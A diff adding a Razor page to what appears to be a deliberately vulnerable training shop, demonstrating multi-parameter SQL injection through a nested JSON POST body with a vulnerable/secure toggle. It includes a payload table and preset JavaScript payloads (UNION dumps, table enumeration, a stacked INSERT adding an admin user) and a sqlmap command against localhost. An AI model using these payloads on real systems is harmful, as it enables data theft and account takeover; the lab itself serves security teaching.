@@ -1,0 +1,491 @@
+@page
+@model VulnShop.Pages.MetersModel
+@{
+    ViewData["Title"] = "Meters — JSON SQLi";
+}
+<!-- VULNERABILITY TYPE: Multi-parameter SQL Injection via nested JSON POST body -->
+
+<div class="row">
+<div class="col-12">
+
+<!-- ── Header ─────────────────────────────────────────────────────────── -->
+<div class="d-flex justify-content-between align-items-center mb-3">
+    <div>
+        <span class="vuln-type-badge stacked" style="background:#7c3aed;">JSON-POST Multi-Param SQLi</span>
+        <h2 class="mb-0"><i class="bi bi-hdd-stack"></i> Meters — Device Search API</h2>
+    </div>
+    <div class="btn-group">
+        <button id="btnVuln"   onclick="setMode('vuln')"   class="btn btn-danger  @(Model.IsVulnMode ? "" : "btn-outline-danger  opacity-50")">🔴 Vulnerable</button>
+        <button id="btnSecure" onclick="setMode('secure')" class="btn btn-success @(Model.IsVulnMode ? "btn-outline-success opacity-50" : "")">🟢 Secure</button>
+    </div>
+</div>
+
+<!-- ── Mode alert ─────────────────────────────────────────────────────── -->
+<div id="alertVuln" class="alert alert-danger @(Model.IsVulnMode ? "" : "d-none")">
+    <strong><i class="bi bi-bug-fill"></i> VULNERABLE MODE</strong> — The POST body carries a double-encoded JSON
+    (<code>genericValues</code> is a JSON string inside JSON). The server parses it and concatenates
+    <strong>5 fields</strong> directly into SQL without sanitisation:
+    <span class="payload-code">ruoli</span>,
+    <span class="payload-code">meterTags</span>,
+    <span class="payload-code">userCodeTags</span>,
+    <span class="payload-code">communicationMode</span>,
+    <span class="payload-code">genericZone</span>.
+    <br><span class="text-warning small">⚠ Each of these fields is an independent injection point — all 5 are exploitable independently.</span>
+</div>
+<div id="alertSecure" class="alert alert-success @(Model.IsVulnMode ? "d-none" : "")">
+    <strong><i class="bi bi-shield-check"></i> SECURE MODE</strong> — All 5 parameters are passed via
+    parameterized queries (<code>@@Ruoli</code>, <code>@@Zone</code> …). Whitelist validation is applied to
+    <code>ruoli</code>, <code>genericService</code> and <code>genericEnvironment</code>.
+</div>
+
+<!-- ── Search form ────────────────────────────────────────────────────── -->
+<div class="card bg-dark border-secondary mb-4">
+    <div class="card-header text-warning fw-bold">
+        <i class="bi bi-funnel"></i> Search Parameters
+        <small class="text-muted ms-2">— fills the <code>genericValues</code> inner JSON</small>
+    </div>
+    <div class="card-body">
+        <div class="row g-3">
+            <!-- Column 1 -->
+            <div class="col-md-4">
+                <h6 class="text-info border-bottom border-secondary pb-1">Device identifiers</h6>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">codute (user code)</label>
+                    <input id="f_codute" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" placeholder="">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">meterSerial</label>
+                    <input id="f_meterSerial" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" placeholder="">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">modemSerial</label>
+                    <input id="f_modemSerial" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" placeholder="">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">idtlt</label>
+                    <input id="f_idtlt" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" placeholder="">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">descrizione</label>
+                    <input id="f_descrizione" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" value="1">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">costruttore (manufacturer)</label>
+                    <input id="f_costruttore" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" placeholder="">
+                </div>
+            </div>
+            <!-- Column 2 -->
+            <div class="col-md-4">
+                <h6 class="text-info border-bottom border-secondary pb-1">Location & device type</h6>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">provincia</label>
+                    <input id="f_provincia" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" placeholder="">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">comune</label>
+                    <input id="f_comune" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" placeholder="">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">impianto (plant)</label>
+                    <input id="f_impianto" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" placeholder="">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">brand</label>
+                    <input id="f_brand" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" placeholder="">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">model</label>
+                    <input id="f_model" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" placeholder="">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label text-muted small">contatoreIntegrato</label>
+                    <input id="f_contatoreIntegrato" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" placeholder="">
+                </div>
+            </div>
+            <!-- Column 3 — INJECTABLE PARAMS -->
+            <div class="col-md-4">
+                <h6 class="text-danger border-bottom border-danger pb-1">
+                    <i class="bi bi-bug-fill"></i> Vulnerable parameters
+                </h6>
+                <div class="mb-2">
+                    <label class="form-label small"><span class="text-danger fw-bold">ruoli</span>
+                        <span class="badge bg-danger ms-1">INJECTABLE</span>
+                    </label>
+                    <input id="f_ruoli" type="text" class="form-control form-control-sm bg-dark border-danger text-warning" value="M,G"
+                           title="SQL injection point: concatenated into IN('value')">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label small"><span class="text-danger fw-bold">meterTags</span>
+                        <span class="badge bg-danger ms-1">INJECTABLE</span>
+                    </label>
+                    <input id="f_meterTags" type="text" class="form-control form-control-sm bg-dark border-danger text-warning" value=""
+                           title="SQL injection point: concatenated into LIKE '%value%'">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label small"><span class="text-danger fw-bold">userCodeTags</span>
+                        <span class="badge bg-danger ms-1">INJECTABLE</span>
+                    </label>
+                    <input id="f_userCodeTags" type="text" class="form-control form-control-sm bg-dark border-danger text-warning" value=""
+                           title="SQL injection point: concatenated into UserCode LIKE '%value%'">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label small"><span class="text-danger fw-bold">communicationMode</span>
+                        <span class="badge bg-danger ms-1">INJECTABLE</span>
+                    </label>
+                    <input id="f_communicationMode" type="text" class="form-control form-control-sm bg-dark border-danger text-warning"
+                           value="');ORDER BY 45;--"
+                           title="SQL injection point: concatenated into = 'value'">
+                </div>
+                <div class="mb-2">
+                    <label class="form-label small"><span class="text-danger fw-bold">genericZone</span>
+                        <span class="badge bg-danger ms-1">INJECTABLE</span>
+                    </label>
+                    <input id="f_genericZone" type="text" class="form-control form-control-sm bg-dark border-danger text-warning" value="###"
+                           title="SQL injection point: concatenated into Zone LIKE '%value%'">
+                </div>
+                <div class="row g-1 mt-1">
+                    <div class="col">
+                        <label class="form-label text-muted small">genericService</label>
+                        <input id="f_genericService" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" value="G" maxlength="1">
+                    </div>
+                    <div class="col">
+                        <label class="form-label text-muted small">genericEnvironment</label>
+                        <input id="f_genericEnvironment" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" value="M" maxlength="1">
+                    </div>
+                    <div class="col">
+                        <label class="form-label text-muted small">topcount</label>
+                        <input id="f_topcount" type="text" class="form-control form-control-sm bg-dark text-light border-secondary" value="100">
+                    </div>
+                </div>
+            </div>
+        </div>
+        <hr class="border-secondary">
+        <div class="d-flex gap-2">
+            <button class="btn btn-warning fw-bold" onclick="sendSearch()">
+                <i class="bi bi-send-fill"></i> Send POST Request
+            </button>
+            <button class="btn btn-outline-secondary btn-sm" onclick="loadPayload('union')">Load UNION payload</button>
+            <button class="btn btn-outline-secondary btn-sm" onclick="loadPayload('dumpall')">Load dump-all payload</button>
+            <button class="btn btn-outline-secondary btn-sm" onclick="loadPayload('tables')">Load table-enum payload</button>
+            <button class="btn btn-outline-secondary btn-sm" onclick="resetFields()">Reset</button>
+        </div>
+    </div>
+</div>
+
+<!-- ── HTTP Request panel ─────────────────────────────────────────────── -->
+<div class="row mb-4">
+    <div class="col-md-6">
+        <div class="card bg-dark border-secondary h-100">
+            <div class="card-header text-info fw-bold small">
+                <i class="bi bi-arrow-up-circle"></i> HTTP Request (POST /meters?mode=<span id="modeLabel">vuln</span>)
+            </div>
+            <div class="card-body p-0">
+                <pre id="reqPanel" class="sql-panel mb-0 small" style="min-height:180px;max-height:320px;overflow:auto;font-size:0.72rem;"></pre>
+            </div>
+        </div>
+    </div>
+    <div class="col-md-6">
+        <div class="card bg-dark border-secondary h-100">
+            <div class="card-header text-info fw-bold small">
+                <i class="bi bi-arrow-down-circle"></i> HTTP Response (JSON)
+            </div>
+            <div class="card-body p-0">
+                <pre id="resPanel" class="sql-panel mb-0 small" style="min-height:180px;max-height:320px;overflow:auto;font-size:0.72rem;">
+— click "Send POST Request" —</pre>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- ── SQL query panel ────────────────────────────────────────────────── -->
+<div id="sqlAccordionWrap" class="accordion mb-4 d-none">
+    <div class="accordion-item">
+        <h2 class="accordion-header">
+            <button class="accordion-button" type="button" data-bs-toggle="collapse" data-bs-target="#sqlCollapse">
+                <i class="bi bi-database-gear me-2"></i> Executed SQL Query
+                <span id="sqlBadge" class="badge bg-danger ms-2">INJECTABLE</span>
+            </button>
+        </h2>
+        <div id="sqlCollapse" class="accordion-collapse collapse show">
+            <div class="accordion-body p-0">
+                <pre id="sqlDisplay" class="sql-panel sql-display mb-0"><code class="language-sql"></code></pre>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- ── Results table ──────────────────────────────────────────────────── -->
+<div id="resultsWrap" class="d-none">
+    <h5 class="text-muted mb-2"><i class="bi bi-table"></i> Results (<span id="resultCount">0</span> rows)</h5>
+    <div class="table-responsive">
+        <table class="table table-dark table-hover table-sm" style="font-size:0.75rem;">
+            <thead class="table-secondary">
+                <tr>
+                    <th>ID</th><th>MeterSerial</th><th>UserCode</th><th>Description</th>
+                    <th>Zone</th><th>Roles</th><th>CommMode</th><th>MeterTags</th>
+                    <th>Province</th><th>Service</th>
+                </tr>
+            </thead>
+            <tbody id="resultsBody"></tbody>
+        </table>
+    </div>
+</div>
+
+<!-- ── Error panel ────────────────────────────────────────────────────── -->
+<div id="errorPanel" class="alert alert-warning d-none">
+    <strong><i class="bi bi-exclamation-triangle"></i> DB Error (exposed in vulnerable mode):</strong>
+    <pre id="errorText" class="mt-2 mb-0 text-danger small"></pre>
+</div>
+
+<!-- ── Exploitation guide ─────────────────────────────────────────────── -->
+<div class="card bg-dark border-warning mt-4">
+    <div class="card-header text-warning fw-bold">
+        <i class="bi bi-terminal"></i> Exploitation Guide — JSON-POST Multi-Param SQLi
+    </div>
+    <div class="card-body">
+        <div class="row">
+            <div class="col-md-6">
+                <h6 class="text-light">Attack structure</h6>
+                <pre class="sql-panel small">POST /meters?mode=vuln HTTP/1.1
+Content-Type: application/json
+
+{
+  "genericValues": "{
+    \"ruoli\":\"M,G\",
+    \"communicationMode\":\"GPRS\",
+    \"genericZone\":\"NORD\"
+  }"
+}</pre>
+                <h6 class="text-light mt-3">Vulnerable SQL (server-side)</h6>
+                <pre class="sql-panel small">-- ruoli injection:
+AND (m.Roles IN ('<span class="text-danger">M','G</span>'))
+
+-- communicationMode injection:
+AND (m.CommunicationMode = '<span class="text-danger">INJECT</span>')
+
+-- genericZone injection:
+AND (m.Zone LIKE '%<span class="text-danger">INJECT</span>%')</pre>
+            </div>
+            <div class="col-md-6">
+                <h6 class="text-light">Payload table</h6>
+                <table class="table table-dark table-sm">
+                    <thead><tr><th>Param</th><th>Payload</th><th>Effect</th></tr></thead>
+                    <tbody>
+                        <tr>
+                            <td class="text-danger">communicationMode</td>
+                            <td><span class="payload-code">');ORDER BY 20--</span></td>
+                            <td class="text-muted small">Column count probe</td>
+                        </tr>
+                        <tr>
+                            <td class="text-danger">communicationMode</td>
+                            <td><span class="payload-code">') UNION SELECT NULL,FlagValue,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM secret_flags--</span></td>
+                            <td class="text-muted small">UNION dump flags</td>
+                        </tr>
+                        <tr>
+                            <td class="text-danger">ruoli</td>
+                            <td><span class="payload-code">M','G') UNION SELECT 1,FlagValue,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20 FROM secret_flags--</span></td>
+                            <td class="text-muted small">UNION via IN clause</td>
+                        </tr>
+                        <tr>
+                            <td class="text-danger">genericZone</td>
+                            <td><span class="payload-code">%' OR '1'='1</span></td>
+                            <td class="text-muted small">Dump all meters</td>
+                        </tr>
+                        <tr>
+                            <td class="text-danger">meterTags</td>
+                            <td><span class="payload-code">%'; INSERT INTO Users(Username,Password,Email,Role) VALUES('hax','hax','h@h.com','admin')--</span></td>
+                            <td class="text-muted small">Stacked: add admin</td>
+                        </tr>
+                    </tbody>
+                </table>
+                <h6 class="text-light mt-2">sqlmap (JSON body)</h6>
+                <pre class="sql-panel small">sqlmap -u "http://localhost:8080/meters?mode=vuln" \
+  --method POST \
+  --headers="Content-Type: application/json" \
+  --data='{"genericValues":"{\"ruoli\":\"*\",\"topcount\":\"100\"}"}' \
+  --dbms=mssql -p "*" --dbs --level=3</pre>
+            </div>
+        </div>
+    </div>
+</div>
+
+</div><!-- /col -->
+</div><!-- /row -->
+
+@section Scripts {
+<script>
+let currentMode = '@(Model.IsVulnMode ? "vuln" : "secure")';
+
+function setMode(m) {
+    currentMode = m;
+    document.getElementById('modeLabel').textContent = m;
+    document.getElementById('alertVuln').classList.toggle('d-none',   m !== 'vuln');
+    document.getElementById('alertSecure').classList.toggle('d-none', m !== 'secure');
+    document.getElementById('btnVuln').className   = 'btn ' + (m === 'vuln'   ? 'btn-danger'  : 'btn-outline-danger  opacity-50');
+    document.getElementById('btnSecure').className = 'btn ' + (m === 'secure' ? 'btn-success' : 'btn-outline-success opacity-50');
+    updateRequestPanel();
+}
+
+function buildInnerJson() {
+    return {
+        codute:                document.getElementById('f_codute').value,
+        coduteOption:          'Equal',
+        meterSerial:           document.getElementById('f_meterSerial').value,
+        meterSerialOption:     'Equal',
+        modemSerial:           document.getElementById('f_modemSerial').value,
+        modemSerialOption:     'Equal',
+        idtlt:                 document.getElementById('f_idtlt').value,
+        idtltOption:           'Equal',
+        descrizione:           document.getElementById('f_descrizione').value,
+        costruttore:           document.getElementById('f_costruttore').value,
+        provincia:             document.getElementById('f_provincia').value,
+        comune:                document.getElementById('f_comune').value,
+        impianto:              document.getElementById('f_impianto').value,
+        brand:                 document.getElementById('f_brand').value,
+        model:                 document.getElementById('f_model').value,
+        contatoreIntegrato:    document.getElementById('f_contatoreIntegrato').value,
+        ruoli:                 document.getElementById('f_ruoli').value,
+        sizeClass:             '',
+        soloInstallati:        'false',
+        annualConsumptionRange:'',
+        devicetype:            '',
+        meterTags:             document.getElementById('f_meterTags').value,
+        userCodeTags:          document.getElementById('f_userCodeTags').value,
+        communicationMode:     document.getElementById('f_communicationMode').value,
+        address:               '',
+        genericService:        document.getElementById('f_genericService').value,
+        genericEnvironment:    document.getElementById('f_genericEnvironment').value,
+        genericZone:           document.getElementById('f_genericZone').value,
+        topcount:              document.getElementById('f_topcount').value
+    };
+}
+
+function buildOuterBody() {
+    const inner = JSON.stringify(buildInnerJson());
+    return { genericValues: inner };
+}
+
+function updateRequestPanel() {
+    const body = buildOuterBody();
+    const pretty = JSON.stringify(body, null, 2);
+    document.getElementById('reqPanel').textContent =
+        `POST /meters?mode=${currentMode} HTTP/1.1\n` +
+        `Host: localhost:8080\n` +
+        `Content-Type: application/json\n\n` +
+        pretty;
+}
+
+// Live-update request panel when any field changes
+document.querySelectorAll('[id^="f_"]').forEach(el =>
+    el.addEventListener('input', updateRequestPanel));
+
+async function sendSearch() {
+    const body = buildOuterBody();
+    updateRequestPanel();
+
+    document.getElementById('resPanel').textContent = '⏳ Sending…';
+    document.getElementById('sqlAccordionWrap').classList.add('d-none');
+    document.getElementById('resultsWrap').classList.add('d-none');
+    document.getElementById('errorPanel').classList.add('d-none');
+
+    let data;
+    try {
+        const resp = await fetch(`/meters?mode=${currentMode}`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(body)
+        });
+        data = await resp.json();
+    } catch (e) {
+        document.getElementById('resPanel').textContent = '❌ Fetch error: ' + e.message;
+        return;
+    }
+
+    document.getElementById('resPanel').textContent = JSON.stringify(data, null, 2);
+
+    // SQL panel
+    if (data.sql) {
+        document.getElementById('sqlAccordionWrap').classList.remove('d-none');
+        const codeEl = document.querySelector('#sqlDisplay code');
+        codeEl.textContent = data.sql;
+        if (window.hljs) hljs.highlightElement(codeEl);
+        document.getElementById('sqlBadge').textContent = currentMode === 'vuln' ? 'INJECTABLE' : 'SAFE';
+        document.getElementById('sqlBadge').className = 'badge ms-2 ' + (currentMode === 'vuln' ? 'bg-danger' : 'bg-success');
+    }
+
+    // Error
+    if (data.error) {
+        document.getElementById('errorPanel').classList.remove('d-none');
+        document.getElementById('errorText').textContent = data.error;
+    }
+
+    // Results
+    if (data.results && data.results.length > 0) {
+        document.getElementById('resultsWrap').classList.remove('d-none');
+        document.getElementById('resultCount').textContent = data.count;
+        const tbody = document.getElementById('resultsBody');
+        tbody.innerHTML = data.results.map(r => `
+            <tr>
+                <td class="text-muted">${r.id}</td>
+                <td class="text-warning font-monospace">${r.meterSerial ?? ''}</td>
+                <td class="text-muted">${r.userCode ?? ''}</td>
+                <td>${(r.description ?? '').substring(0,40)}</td>
+                <td>${r.zone ?? ''}</td>
+                <td><span class="badge bg-secondary">${r.roles ?? ''}</span></td>
+                <td>${r.communicationMode ?? ''}</td>
+                <td class="text-muted small">${r.meterTags ?? ''}</td>
+                <td>${r.province ?? ''}</td>
+                <td>${r.service ?? ''}</td>
+            </tr>`).join('');
+    }
+}
+
+// Preset payloads
+const PAYLOADS = {
+    union: {
+        ruoli:             "M,G",
+        meterTags:         "",
+        userCodeTags:      "",
+        communicationMode: "') UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM secret_flags--",
+        genericZone:       ""
+    },
+    dumpall: {
+        ruoli:             "M,G",
+        meterTags:         "",
+        userCodeTags:      "",
+        communicationMode: "",
+        genericZone:       "%' OR '1'='1"
+    },
+    tables: {
+        ruoli:             "M,G",
+        meterTags:         "%' AND 1=2 UNION SELECT table_name,table_schema,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM information_schema.tables--",
+        userCodeTags:      "",
+        communicationMode: "",
+        genericZone:       ""
+    }
+};
+
+function loadPayload(name) {
+    const p = PAYLOADS[name];
+    if (!p) return;
+    document.getElementById('f_ruoli').value             = p.ruoli;
+    document.getElementById('f_meterTags').value         = p.meterTags;
+    document.getElementById('f_userCodeTags').value      = p.userCodeTags;
+    document.getElementById('f_communicationMode').value = p.communicationMode;
+    document.getElementById('f_genericZone').value       = p.genericZone;
+    updateRequestPanel();
+}
+
+function resetFields() {
+    document.getElementById('f_ruoli').value             = 'M,G';
+    document.getElementById('f_meterTags').value         = '';
+    document.getElementById('f_userCodeTags').value      = '';
+    document.getElementById('f_communicationMode').value = "');ORDER BY 45;--";
+    document.getElementById('f_genericZone').value       = '###';
+    updateRequestPanel();
+}
+
+// Init
+updateRequestPanel();
+</script>
+}
